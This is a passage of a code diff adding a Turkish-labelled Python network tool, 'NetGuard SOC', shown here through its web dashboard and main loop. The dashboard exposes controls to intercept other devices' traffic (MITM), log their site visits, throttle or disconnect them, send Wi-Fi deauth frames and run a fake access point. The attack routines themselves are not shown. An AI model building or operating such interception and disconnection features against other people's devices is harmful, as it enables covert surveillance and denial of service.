+          : d.control_mode === "watch" ? '<span class="tag tag-watch">İzlemede</span>'
+          : d.active ? '<span class="tag tag-on">Aktif</span>'
+          : '<span class="tag tag-off">Pasif</span>'}
+      </td>
+      <td class="act-cell"></td>
+    `;
+
+    const tdAct = tr.querySelector(".act-cell");
+    const grp = document.createElement("div");
+    grp.className = "btn-group";
+
+    if (d.ip === appData.own_ip || d.ip === appData.gateway) {
+      const bDet = document.createElement("button");
+      bDet.className = "btn btn-watch";
+      bDet.innerHTML = `${UI_ICONS.target} Paneli Aç`;
+      bDet.onclick = () => openDeviceFocus(d.ip, d.mac, false);
+      grp.appendChild(bDet);
+
+      const bScan = document.createElement("button");
+      bScan.className = "btn btn-ghost";
+      bScan.innerHTML = `${UI_ICONS.search} Tara`;
+      bScan.title = "Açık portları ve servisleri tara";
+      bScan.onclick = () => scanDevicePorts(d.ip, d.mac);
+      grp.appendChild(bScan);
+    } else {
+      const bWatch = document.createElement("button");
+      bWatch.className = "btn btn-watch" + (d.control_mode === "watch" ? " active" : "");
+      bWatch.innerHTML = d.control_mode === "watch" ? `${UI_ICONS.target} Odak` : `${UI_ICONS.eye} İzle`;
+      bWatch.disabled = !appData.has_scapy;
+      bWatch.onclick = () => openDeviceFocus(d.ip, d.mac, true);
+
+      const bThr = document.createElement("button");
+      bThr.className = "btn btn-amber" + (d.control_mode === "throttle" ? " active" : "");
+      bThr.innerHTML = d.control_mode === "throttle" ? `${UI_ICONS.check} Normal` : `${UI_ICONS.gauge} Yavaşlat`;
+      bThr.disabled = !appData.has_scapy;
+      bThr.onclick = () => setDeviceMode(d.ip, d.mac, d.control_mode === "throttle" ? "normal" : "throttle");
+
+      const bBlock = document.createElement("button");
+      bBlock.className = "btn btn-block" + (d.control_mode === "block" ? " active" : "");
+      bBlock.innerHTML = d.control_mode === "block" ? `${UI_ICONS.check} Geri Al` : `${UI_ICONS.ban} Ağdan At`;
+      bBlock.disabled = !appData.has_scapy;
+      bBlock.onclick = () => setDeviceMode(d.ip, d.mac, d.control_mode === "block" ? "normal" : "block");
+
+      grp.append(bWatch, bThr, bBlock);
+
+      const bScan = document.createElement("button");
+      bScan.className = "btn btn-ghost";
+      bScan.innerHTML = `${UI_ICONS.search} Tara`;
+      bScan.title = "Açık portları ve servisleri tara";
+      bScan.onclick = () => scanDevicePorts(d.ip, d.mac);
+      grp.appendChild(bScan);
+
+      if (!d.active) {
+        const bWol = document.createElement("button");
+        bWol.className = "btn btn-ghost";
+        bWol.innerHTML = `${UI_ICONS.zap} Uyandır`;
+        bWol.onclick = () => sendWol(d.mac);
+        grp.appendChild(bWol);
+      }
+    }
+    tdAct.appendChild(grp);
+    tb.appendChild(tr);
+  });
+}
+
+function renderFocusPanel() {
+  if (!appData) return;
+  const sel = $("focusSelect");
+  const curVal = focusIp || "";
+  sel.innerHTML = '<option value="">-- İzlenecek Cihazı Seçin --</option>' +
+    appData.devices.map(d => `<option value="${d.ip}" ${d.ip === curVal ? "selected" : ""}>${d.ip} — ${d.display_name} (${d.vendor}) ${d.control_mode === "watch" ? "[CANLI İZLENİYOR]" : d.control_mode === "block" ? "[ATILDI]" : ""}</option>`).join("");
+
+  const d = appData.devices.find(x => x.ip === focusIp);
+  if (!d) {
+    $("focusEmpty").style.display = "block";
+    $("focusContent").style.display = "none";
+    return;
+  }
+
+  $("focusEmpty").style.display = "none";
+  $("focusContent").style.display = "block";
+
+  $("fcSub").textContent = `${d.device_type} · ${d.control_mode === "watch" ? "GERÇEK TRAFİK KÖPRÜSÜ (MITM) AKTİF" : d.control_mode === "block" ? "AĞ BAĞLANTISI KESİLDİ" : "STANDART GÖRÜNÜM"}`;
+  $("fcTitle").textContent = `${d.display_name} (${d.ip})`;
+  $("fcMeta").textContent = `MAC: ${d.mac} · Üretici: ${d.vendor} · Açık Portlar: ${(d.ports && d.ports.length) ? d.ports.join(", ") : "Yok"}`;
+
+  $("fcDown").textContent = d.down_kbps + " Kbps";
+  $("fcDownPeak").textContent = "Zirve: " + d.peak_down_kbps + " Kbps";
+  $("fcUp").textContent = d.up_kbps + " Kbps";
+  $("fcUpPeak").textContent = "Zirve: " + d.peak_up_kbps + " Kbps";
+  $("fcTot").textContent = fmtB((d.rx_bytes || 0) + (d.tx_bytes || 0));
+  $("fcTotSub").textContent = `↓ ${fmtB(d.rx_bytes || 0)} · ↑ ${fmtB(d.tx_bytes || 0)}`;
+  $("fcApp").textContent = d.current_app || "-";
+  $("fcPing").textContent = "Gecikme: " + (d.ping_ms != null ? d.ping_ms + " ms" : "Yanıt yok");
+
+  const actBox = $("fcActions");
+  actBox.replaceChildren();
+  if (d.ip !== appData.own_ip && d.ip !== appData.gateway) {
+    const bW = document.createElement("button");
+    bW.className = "btn btn-watch" + (d.control_mode === "watch" ? " active" : "");
+    bW.textContent = d.control_mode === "watch" ? "⏹ İzlemeyi Durdur" : "👁️ Gerçek Trafiği İzle (MITM)";
+    bW.disabled = !appData.has_scapy;
+    bW.onclick = () => setDeviceMode(d.ip, d.mac, d.control_mode === "watch" ? "normal" : "watch");
+
+    const bB = document.createElement("button");
+    bB.className = "btn btn-block" + (d.control_mode === "block" ? " active" : "");
+    bB.textContent = d.control_mode === "block" ? "✓ İnterneti Geri Ver" : "⛔ Cihazı Ağdan At";
+    bB.disabled = !appData.has_scapy;
+    bB.onclick = () => setDeviceMode(d.ip, d.mac, d.control_mode === "block" ? "normal" : "block");
+
+    const bDeauth = document.createElement("button");
+    bDeauth.className = "btn btn-amber";
+    bDeauth.textContent = "📡 802.11 Deauth Gönder";
+    bDeauth.title = "Monitor Mode adaptör varsa havadan Wi-Fi bağlantısını koparır";
+    bDeauth.disabled = !appData.has_scapy;
+    bDeauth.onclick = () => sendDeauth(d.mac);
+
+    actBox.append(bW, bB, bDeauth);
+  }
+
+  $("blockedDomainsList").innerHTML = (d.blocked_domains && d.blocked_domains.length)
+    ? d.blocked_domains.map(dom => `<span class="tag tag-blk" style="cursor:pointer" onclick="toggleDomainBlock('${d.ip}','${dom}','remove')">🚫 ${dom} ✕</span>`).join("")
+    : '<span style="color:var(--dim);font-size:11px">Bu cihaz için engellenmiş site yok.</span>';
+
+  $("fcTimeline").innerHTML = (d.timeline && d.timeline.length)
+    ? d.timeline.map(st => `
+        <div class="step-item ${st.type}">
+          <span class="feed-time">${st.time}</span>
+          <div style="flex:1">
+            <div style="font-weight:600;color:var(--text)">${st.title} ${st.count > 1 ? `<span class="port-badge">x${st.count}</span>` : ""}</div>
+            <div style="font-size:11px;color:var(--muted);margin-top:2px">${st.detail}</div>
+          </div>
+        </div>`).join("")
+    : '<div style="color:var(--dim);font-size:12px;padding:12px">Henüz adım kaydedilmedi. Cihazın adımlarını görmek için <b>"Gerçek Trafiği İzle"</b> butonuna basın.</div>';
+
+  const sf = $("fcSiteFilter").value.trim().toLowerCase();
+  const sitesFiltered = (d.recent_sites || []).filter(s => !s.is_noise && (!sf || s.site.includes(sf) || s.brand.toLowerCase().includes(sf)));
+  $("fcSites").innerHTML = sitesFiltered.length
+    ? sitesFiltered.map(s => `
+        <div class="site-card">
+          <div class="site-left">
+            <span class="feed-time">${s.time}</span>
+            <span class="site-brand">${s.brand}</span>
+            <span class="site-root">${s.site}</span>
+          </div>
+          <button class="btn btn-block" style="padding:4px 8px;font-size:10.5px" onclick="toggleDomainBlock('${d.ip}','${s.site}','add')">Engelle</button>
+        </div>`).join("")
+    : '<div style="color:var(--dim);font-size:12px;padding:12px">Site ziyareti bekleniyor...</div>';
+
+    const vList = d.vulns || [];
+  $("fcVulns").innerHTML = vList.length
+    ? vList.map(v => {
+        const isPatched = v.status === "Yamalandı";
+        const sevCls = v.severity === "Kritik" ? "tag-blk" : v.severity === "Yüksek" ? "tag-rogue" : "tag-watch";
+        return `<div class="site-card">
+          <div class="site-left">
+            <span class="tag ${isPatched ? 'tag-on' : sevCls}">${escHtml(v.severity)}</span>
+            <span class="port-badge">${escHtml(v.cve)}</span>
+            ${v.port ? `<span class="mono" style="color:var(--muted)">${escHtml(v.port)} ${escHtml(v.service)}</span>` : ""}
+            <span style="color:${isPatched ? 'var(--dim);text-decoration:line-through' : 'var(--text)'}">${escHtml(v.note || v.version || "-")}</span>
+          </div>
+          <div class="btn-group">
+            <button class="btn ${isPatched ? 'btn-ghost' : 'btn-norm'}" style="padding:4px 8px;font-size:11px" onclick="setVulnStatus('${v.id}','${isPatched ? 'Açık' : 'Yamalandı'}')">${isPatched ? 'Tekrar Aç' : '✓ Yamalandı'}</button>
+            <button class="btn btn-block" style="padding:4px 8px;font-size:11px" onclick="deleteVuln('${v.id}')">Sil</button>
+          </div>
+        </div>`;
+      }).join("")
+    : '<div style="color:var(--dim);font-size:12px;padding:12px">Bu cihaz için kayıtlı zafiyet veya yama notu yok. Derin tarama sonuçlarından "+ CVE Kaydet" ile ekleyebilirsiniz.</div>';
+
+  $("fcRemotes").innerHTML = (d.remote_ips && d.remote_ips.length)
+    ? d.remote_ips.map(r => `
+        <div class="feed-item">
+          <span class="feed-time">${r.time}</span>
+          <span class="feed-ip">${r.ip}</span>
+          <span class="feed-proto">${r.proto}</span>
+        </div>`).join("")
+    : '<div style="color:var(--dim);font-size:12px;padding:12px">Harici IP bağlantısı bekleniyor...</div>';
+
+  const fHist = d.history || [];
+  drawChart("focusChart", [
+    {data: fHist.map(x => x.d), color: "#34d399"},
+    {data: fHist.map(x => x.u), color: "#38bdf8"}
+  ], 90, "90 sn önce");
+}
+
+function renderFeeds() {
+  if (!appData) return;
+  const showNoise = $("showNoiseToggle").checked;
+  const cleanLogs = appData.dns_logs.filter(x => showNoise || !x.is_noise);
+
+  if (!dnsPaused) {
+    const qDns = $("dnsSearch").value.trim().toLowerCase();
+    const dnsFiltered = cleanLogs.filter(x =>
+      !qDns || x.ip.includes(qDns) || x.site.includes(qDns) ||
+      x.brand.toLowerCase().includes(qDns) || (x.device_name || "").toLowerCase().includes(qDns)
+    );
+
+    $("fullDnsFeed").innerHTML = dnsFiltered.length
+      ? dnsFiltered.map(x => `
+          <div class="site-card">
+            <div class="site-left">
+              <span class="feed-time">${x.time}</span>
+              <span class="site-dev">📱 ${x.device_name} (${x.ip})</span>
+              <span class="site-brand">${x.brand}</span>
+              <span class="site-root">${x.site}</span>
+              <span class="site-raw">${x.raw_domain !== x.site ? "(" + x.raw_domain + ")" : ""}</span>
+            </div>
+            <span class="feed-proto ${x.proto === 'ENGELLENDİ' ? 'blk' : ''}">${x.proto}</span>
+          </div>`).join("")
+      : '<div style="color:var(--dim);font-size:12px;padding:12px">Henüz kullanıcı site ziyareti yakalanmadı.</div>';
+  }
+
+  $("miniDnsFeed").innerHTML = cleanLogs.slice(0, 10).map(x => `
+    <div class="site-card" style="padding:8px 11px">
+      <div class="site-left" style="gap:8px">
+        <span class="feed-time">${x.time}</span>
+        <span class="site-dev" style="font-size:11px">${x.device_name}</span>
+        <span class="site-brand" style="font-size:12.5px">${x.brand}</span>
+        <span class="site-root">${x.site}</span>
+      </div>
+    </div>`).join("") || '<div style="color:var(--dim);font-size:12px">Site ziyareti bekleniyor...</div>';
+
+  const evHtml = appData.events.length
+    ? appData.events.map(e => {
+        const col = e.kind === "uyarı" ? "var(--amber)" : e.kind === "yeni" ? "var(--cyan)" : "var(--muted)";
+        return `<div class="feed-item">
+          <span class="feed-time">${e.time}</span>
+          <span style="color:${col};font-weight:700;font-size:10px;text-transform:uppercase;min-width:48px">${e.kind}</span>
+          <span>${e.msg}</span>
+        </div>`;
+      }).join("")
+    : '<div style="color:var(--dim);font-size:12px;padding:12px">Henüz olay kaydı yok.</div>';
+
+  $("fullEventFeed").innerHTML = evHtml;
+  $("miniEventFeed").innerHTML = appData.events.slice(0, 12).map(e => `
+    <div class="feed-item">
+      <span class="feed-time">${e.time}</span>
+      <span>${e.msg}</span>
+    </div>`).join("") || '<div style="color:var(--dim);font-size:12px">Olay bekleniyor...</div>';
+}
+
+async function update() {
+  try {
+    const ctrl = new AbortController();
+    const tid = setTimeout(() => ctrl.abort(), 3000);
+    const r = await fetch("/api/data", {cache: "no-store", signal: ctrl.signal});
+    clearTimeout(tid);
+    if (!r.ok) throw Error("HTTP " + r.status);
+    appData = await r.json();
+    failCount = 0;
+
+    $("statusDot").className = "dot";
+    $("statusText").textContent = "CANLI İZLEME AKTİF";
+    $("metaLine").textContent = `Son güncelleme: ${appData.time} · Hedef: ${appData.target} · ${appData.scanning ? "Ağ taranıyor..." : "Son tarama: " + (appData.last_scan || "-")}`;
+
+    $("sbIface").textContent = appData.iface;
+    $("sbNet").textContent = appData.network;
+    $("sbGw").textContent = appData.gateway || "-";
+    $("sbOwn").textContent = appData.own_ip;
+    $("sbScapy").textContent = appData.has_scapy ? "Aktif (Npcap)" : "Eksik";
+    $("sbScapy").className = "sys-val " + (appData.has_scapy ? "ok" : "warn");
+
+    const activeDevs = appData.devices.filter(x => x.active).length;
+    const cleanSiteCount = appData.dns_logs.filter(x => !x.is_noise).length;
+    $("navDevCount").textContent = activeDevs;
+    $("navDnsCount").textContent = cleanSiteCount;
+    $("navEvCount").textContent = appData.events.length;
+
+    const watchedCount = appData.devices.filter(x => x.control_mode === "watch").length;
+    $("navFocusBadge").textContent = watchedCount ? `${watchedCount} CANLI` : "ODAK";
+    $("navFocusBadge").className = "nav-badge" + (watchedCount ? " live" : "");
+
+    // Fake Wi-Fi status
+    const fw = appData.fake_wifi || {};
+    $("navWifiBadge").textContent = fw.active ? "AKTİF" : "KAPALI";
+    $("navWifiBadge").className = "nav-badge " + (fw.active ? "live" : "off");
+    $("apStatusBadge").className = "tag " + (fw.active ? "tag-on" : "tag-off");
+    $("apStatusBadge").textContent = fw.active ? `YAYINDA: ${fw.ssid} (${fw.virtual_ip || '192.168.137.1'})` : "YAYIN KAPALI";
+
+    const t = appData.traffic;
+    $("kpiDown").textContent = t.down.toFixed(2) + " Mbps";
+    $("kpiDownSub").textContent = "Zirve: " + t.peak_down.toFixed(2) + " Mbps";
+    $("kpiUp").textContent = t.up.toFixed(2) + " Mbps";
+    $("kpiUpSub").textContent = "Zirve: " + t.peak_up.toFixed(2) + " Mbps";
+
+    const gw = appData.ping.gateway;
+    $("kpiGw").textContent = gw.last != null ? gw.last.toFixed(0) + " ms" : "-- ms";
+    $("kpiGw").className = "kpi-val " + msCls(gw.last);
+    $("kpiGwSub").textContent = gw.avg != null ? `Ort ${gw.avg.toFixed(0)} ms · Kayıp %${gw.loss.toFixed(0)}` : "Ölçülüyor...";
+
+    const net = appData.ping.internet;
+    $("kpiInet").textContent = net.last != null ? net.last.toFixed(0) + " ms" : "-- ms";
+    $("kpiInet").className = "kpi-val " + msCls(net.last);
+    $("kpiInetSub").textContent = net.avg != null ? `Ort ${net.avg.toFixed(0)} ms · Kayıp %${net.loss.toFixed(0)}` : "Ölçülüyor...";
+
+    $("kpiDevs").textContent = activeDevs;
+    $("kpiDevsSub").textContent = "Toplam kayıtlı cihaz: " + appData.devices.length;
+    $("kpiTot").textContent = "↓ " + fmtB(t.total_down);
+    $("kpiTotSub").textContent = `↑ ${fmtB(t.total_up)} · Açık bağlantı: ${t.connections ?? 0}`;
+
+    renderOverviewWidgets();
+    renderNetworkDensity();
+    renderDevices();
+    renderFocusPanel();
+    renderFeeds();
+
+    const hs = appData.history;
+    drawChart("trafficChart", [{data: hs.map(x => x.d), color: "#34d399"}, {data: hs.map(x => x.u), color: "#38bdf8"}], 300, "5 dk önce");
+    drawChart("pingChart", [{data: hs.map(x => x.gw), color: "#38bdf8"}, {data: hs.map(x => x.net), color: "#fbbf24"}], 300, "5 dk önce");
+    if ($("tab-topology").classList.contains("active")) drawTopology();
+  } catch (e) {
+    failCount++;
+    if (failCount >= 3) {
+      $("statusDot").className = "dot off";
+      $("statusText").textContent = "YENİDEN BAĞLANIYOR...";
+    }
+  }
+}
+
+$("devSearch").addEventListener("input", renderDevices);
+$("dnsSearch").addEventListener("input", renderFeeds);
+$("fcSiteFilter").addEventListener("input", renderFocusPanel);
+window.addEventListener("resize", () => {
+  if (appData) {
+    const hs = appData.history;
+    drawChart("trafficChart", [{data: hs.map(x => x.d), color: "#34d399"}, {data: hs.map(x => x.u), color: "#38bdf8"}], 300, "5 dk önce");
+    drawChart("pingChart", [{data: hs.map(x => x.gw), color: "#38bdf8"}, {data: hs.map(x => x.net), color: "#fbbf24"}], 300, "5 dk önce");
+    renderFocusPanel();
+    if ($("tab-topology").classList.contains("active")) drawTopology();
+  }
+});
+
+update();
+setInterval(update, 1000);
+</script>
+</body>
+</html>
+"""
+
+
+# ---------------------------------------------------------------- terminal çıktısı
+def spark(vals, width=40):
+    vals = list(vals)[-width:]
+    mx = max((v for v in vals if v is not None), default=0) or 1
+    return "".join(" " if v is None else BARS[min(7, int(v / mx * 7))]
+                   for v in vals)
+
+
+def fmt_bytes(n):
+    for unit in ("B", "KB", "MB", "GB", "TB"):
+        if n < 1024:
+            return f"{n:.1f} {unit}"
+        n /= 1024
+    return f"{n:.1f} PB"
+
+
+def ms_col(v):
+    if v is None:
+        return RED
+    return G if v < 50 else Y if v < 150 else RED
+
+
+def ping_line(label, ip, stats):
+    last, avg, mn, mx, loss = stats.summary()
+    if not stats.h:
+        return f"  {label:<9} {ip:<15} ölçülüyor..."
+    now = "yanıt yok" if last is None else f"{last:.0f} ms"
+    detail = "" if avg is None else (
+        f"ort {avg:.0f} | min {mn:.0f} | maks {mx:.0f} | ")
+    lc = G if loss == 0 else Y if loss < 10 else RED
+    return (f"  {label:<9} {ip:<15} {ms_col(last)}{now:<10}{R} "
+            f"{GR}{detail}{R}kayıp {lc}%{loss:.0f}{R}  "
+            f"{C}{spark(stats.h)}{R}")
+
+
+def devices_table(devices, insp):
+    cols = [("IP", 15), ("MAC", 17), ("ÜRETİCİ", 18), ("CİHAZ / ETİKET", 22),
+            ("TRAFİK (Kbps)", 15), ("PING", 7), ("DURUM", 10)]
+    lines = ["  " + B + " ".join(n.ljust(w) for n, w in cols) + R]
+    if not devices:
+        lines.append(f"  {GR}Cihaz bulunamadı / tarama bekleniyor...{R}")
+    for d in devices[:30]:
+        ip = d["ip"]
+        st_b = insp.dev_stats.get(ip) if insp else None
+        rate_s = f"↓{st_b['down_kbps']}/↑{st_b['up_kbps']}" if st_b else "-"
+        lat = f"{d['ping_ms']}ms" if d.get("ping_ms") is not None else "-"
+        label = d.get("alias") or d["device_type"]
+        vals = [ip, d["mac"], d["vendor"], label, rate_s, lat]
+        row = " ".join(str(v)[:w].ljust(w) for v, (_, w) in zip(vals, cols))
+        mode = insp.modes.get(ip, {}).get("mode") if insp else None
+        if mode == "block":
+            st = RED + "Atıldı".ljust(10)
+        elif mode == "throttle":
+            st = Y + "Kısıtlı".ljust(10)
+        elif mode == "watch":
+            st = C + "Odak İzle".ljust(10)
+        else:
+            st = (G + "Aktif".ljust(10) if d["active"] else GR + "Pasif".ljust(10))
+        lines.append("  " + row + " " + st + R)
+    return lines
+
+
+def render(traffic, gw_stats, net_stats, sc, insp, args, web_url):
+    L = [f"{B}{C}NETGUARD SOC v5.0{R}  {GR}{datetime.now():%H:%M:%S} | "
+         f"arayüz: {traffic.iface} | ağ: {sc.net} | bu PC: {sc.own_ip}{R}", ""]
+    L.append(f"{B}TRAFİK{R}")
+    L.append(f"  {G}↓ {traffic.cur_d:8.3f} Mbps{R} (zirve {traffic.peak_d:.2f}) "
+             f"{G}{spark(traffic.down)}{R}")
+    L.append(f"  {C}↑ {traffic.cur_u:8.3f} Mbps{R} (zirve {traffic.peak_u:.2f}) "
+             f"{C}{spark(traffic.up)}{R}")
+    n = conn_count()
+    L.append(f"  {GR}Oturum toplamı: ↓ {fmt_bytes(traffic.tot_d)}  "
+             f"↑ {fmt_bytes(traffic.tot_u)}"
+             f"{'' if n is None else f'  | açık bağlantı: {n}'}{R}")
+    L += ["", f"{B}PING{R}",
+          ping_line("Modem", sc.gateway or "-", gw_stats),
+          ping_line("İnternet", args.target, net_stats), ""]
+    active = sum(1 for d in sc.devices if d["active"])
+    state = f"{Y}taranıyor...{R}" if sc.scanning else (
+        f"{GR}son tarama {sc.last_scan:%H:%M:%S}{R}" if sc.last_scan
+        else f"{GR}bekleniyor{R}")
+    L.append(f"{B}CİHAZLAR{R}  {len(sc.devices)} kayıt, {G}{active} aktif{R}  ({state})")
+    L += devices_table(sc.devices, insp)
+    web_info = f" | Web Kontrol Merkezi: {C}{web_url}{GR}" if web_url else ""
+    L += ["", f"{GR}Çıkış: Ctrl+C{web_info}{R}"]
+    sys.stdout.write("\033[H" + "\n".join(l + "\033[K" for l in L) + "\n\033[J")
+    sys.stdout.flush()
+
+
+# ---------------------------------------------------------------- ana akış
+def main():
+    ap = argparse.ArgumentParser(description="NetGuard SOC v5.0 - Sahte Wi-Fi, DPI ve Ağ Kontrol Merkezi")
+    ap.add_argument("--iface", help="Arayüz adı (örn. Wi-Fi). Boşsa otomatik")
+    ap.add_argument("--gateway", help="Modem IP (boşsa otomatik)")
+    ap.add_argument("--subnet", help="Taranacak ağ (örn. 192.168.1.0/24)")
+    ap.add_argument("--target", default="8.8.8.8", help="İnternet ping hedefi")
+    ap.add_argument("--scan-interval", type=int, default=6, help="Tarama aralığı (sn)")
+    ap.add_argument("--json", default=os.path.join(LOG_DIR, "devices.json"))
+    ap.add_argument("--host", default="127.0.0.1", help="Web paneli IP")
+    ap.add_argument("--port", type=int, default=8080, help="Web paneli portu")
+    ap.add_argument("--no-web", action="store_true", help="Web panelini kapat")
+    args = ap.parse_args()
+
+    try:
+        sys.stdout.reconfigure(encoding="utf-8")
+    except Exception:
+        pass
+    if IS_WIN:
+        os.system("")
+
+    gateway, gw_iface_ip = find_gateway()
+    info = iface_info(name=args.iface) if args.iface else (
+        iface_info(ip=gw_iface_ip) if gw_iface_ip else None)
+    if not info:
+        sys.exit("Ağ arayüzü bulunamadı. --iface \"Wi-Fi\" ile belirt.")
+    iface, own_ip, mask, own_mac = info
+    gateway = args.gateway or gateway
+
+    if args.subnet:
+        net = ipaddress.ip_network(args.subnet, strict=False)
+    else:
+        net = ipaddress.ip_network(f"{own_ip}/{mask}", strict=False)
+        # Gerçek ağ maskesi çok büyükse (örn. taşıyıcı seviyesi /16, /12 gibi
+        # devasa ağlar) tüm aralığı taramak pratik değildir; bu durumda IP'nin
+        # bulunduğu makul genişlikteki bir /21 dilimine (2046 adres) sınırlanır.
+        # Normal ev/ofis ağları (/24, /23, /22, /21) olduğu gibi taranır.
+        if net.prefixlen < 21:
+            net = ipaddress.ip_network(f"{own_ip}/21", strict=False)
+
+    sc = Scanner(net, gateway, own_ip, own_mac, args.json)
+    traffic = Traffic(iface)
+    gw_stats = PingStats("Modem")
+    net_stats = PingStats("İnternet")
+    history = deque(maxlen=HIST_LEN)
+    inspector = DeviceInspector(iface, gateway, own_ip, own_mac)
+    fake_wifi = FakeWifiManager()
+    fake_wifi.get_status()
+
+    CTX.update({
+        "traffic": traffic,
+        "scanner": sc,
+        "gw": gw_stats,
+        "net": net_stats,
+        "target": args.target,
+        "history": history,
+        "inspector": inspector,
+        "fake_wifi": fake_wifi,
+    })
+
+    web_url = None
+    if not args.no_web:
+        start_web(args.host, args.port)
+        web_url = f"http://{args.host}:{args.port}"
+        add_event("bilgi", f"NetGuard SOC v5.0 başlatıldı ({web_url})")
+
+    stop = threading.Event()
+
+    def scan_loop():
+        while not stop.is_set():
+            try:
+                sc.scan()
+            except Exception:
+                pass
+            stop.wait(args.scan_interval)
+
+    threads = [threading.Thread(target=scan_loop, daemon=True),
+               threading.Thread(target=ping_loop,
+                                args=(net_stats, args.target, stop),
+                                daemon=True)]
+    if gateway:
+        threads.append(threading.Thread(target=ping_loop,
+                                        args=(gw_stats, gateway, stop),
+                                        daemon=True))
+    for t in threads:
+        t.start()
+
+    sys.stdout.write("\033[2J")
+    try:
+        while True:
+            t0 = time.monotonic()
+            dt = traffic.update()
+            inspector.tick_rates(dt)
+            history.append({
+                "d": round(traffic.cur_d, 3),
+                "u": round(traffic.cur_u, 3),
+                "gw": gw_stats.h[-1] if gw_stats.h else None,
+                "net": net_stats.h[-1] if net_stats.h else None,
+            })
+            log_traffic_csv(traffic, gw_stats, net_stats)
+            render(traffic, gw_stats, net_stats, sc, inspector, args, web_url)
+            time.sleep(max(0.05, 1.0 - (time.monotonic() - t0)))
+    except KeyboardInterrupt:
+        stop.set()
+        inspector.stop_event.set()
+        print("\nAktif izleme, DNS engelleri ve ARP kuralları temizleniyor...")
+        inspector.release_all()
+        print("Kapatıldı.")
+
+
+if __name__ == "__main__":
+    main()
